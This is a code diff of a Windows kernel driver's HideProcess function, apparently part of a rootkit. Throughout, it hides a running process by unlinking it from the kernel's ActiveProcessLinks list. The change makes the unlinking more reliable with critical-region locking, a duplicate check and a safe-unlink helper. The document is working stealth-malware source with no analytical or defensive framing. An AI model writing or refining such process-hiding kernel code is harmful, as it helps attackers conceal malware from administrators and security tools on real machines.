@@ -105,32 +105,43 @@ NTSTATUS ProcessHandler::HideProcess(_In_ ULONG pid) {
 	if (!NT_SUCCESS(status))
 		return status;
 
-	PLIST_ENTRY processListEntry = reinterpret_cast<PLIST_ENTRY>(reinterpret_cast<ULONG_PTR>(targetProcess) + activeProcessLinkListOffset);
+	PLIST_ENTRY processListEntry = reinterpret_cast<PLIST_ENTRY>(
+		reinterpret_cast<ULONG_PTR>(targetProcess) + activeProcessLinkListOffset);
 
-	// Using the ActiveProcessLinks lock to avoid accessing problems.
-	PEX_PUSH_LOCK listLock = reinterpret_cast<PEX_PUSH_LOCK>(reinterpret_cast<ULONG_PTR>(targetProcess) + lockOffset);
+	PEX_PUSH_LOCK listLock = reinterpret_cast<PEX_PUSH_LOCK>(
+		reinterpret_cast<ULONG_PTR>(targetProcess) + lockOffset);
+
+	KeEnterCriticalRegion();
 	ExAcquirePushLockExclusive(listLock);
 
-	// Saving the hidden process' list entry for the future to release it.
+	if (FindProcess(pid, ProcessType::Hidden)) {
+		ExReleasePushLockExclusive(listLock);
+		KeLeaveCriticalRegion();
+		ObDereferenceObject(targetProcess);
+		return STATUS_SUCCESS;
+	}
+
+	if (!TryUnlinkEntrySafe(processListEntry)) {
+		ExReleasePushLockExclusive(listLock);
+		KeLeaveCriticalRegion();
+		ObDereferenceObject(targetProcess);
+		return STATUS_UNSUCCESSFUL;
+	}
+
 	entry.OriginalEntry = processListEntry;
 	entry.Pid = pid;
 
 	if (!AddHiddenProcess(entry)) {
 		ExReleasePushLockExclusive(listLock);
+		KeLeaveCriticalRegion();
 		ObDereferenceObject(targetProcess);
 		return STATUS_UNSUCCESSFUL;
 	}
 
-	__try {
-		RemoveEntryList(processListEntry);
-	}
-	__except (EXCEPTION_EXECUTE_HANDLER) {
-		status = GetExceptionCode();
-		RemoveListEntry(&hiddenProcesses, &entry);
-	}
 	ExReleasePushLockExclusive(listLock);
+	KeLeaveCriticalRegion();
 	ObDereferenceObject(targetProcess);
-	return status;
+	return STATUS_SUCCESS;
 }
 
 /*
